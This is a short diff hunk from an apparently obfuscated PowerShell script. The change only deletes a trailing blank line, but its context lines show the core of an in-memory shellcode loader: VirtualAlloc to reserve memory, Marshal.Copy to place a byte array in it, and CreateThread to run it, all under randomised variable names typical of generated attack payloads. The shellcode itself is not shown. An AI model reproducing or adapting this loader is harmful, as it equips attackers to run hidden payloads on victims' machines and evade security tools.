@@ -15,4 +15,3 @@ $xxakPQWwPNnCo = $AmaHXyKHVkcTgPc::VirtualAlloc(0,[Math]::Max($ZupIDUuOKFaFU.Len
 [System.Runtime.InteropServices.Marshal]::Copy($ZupIDUuOKFaFU,0,$xxakPQWwPNnCo,$ZupIDUuOKFaFU.Length)
 
 $AmaHXyKHVkcTgPc::CreateThread(0,0,$xxakPQWwPNnCo,0,0,0)
-
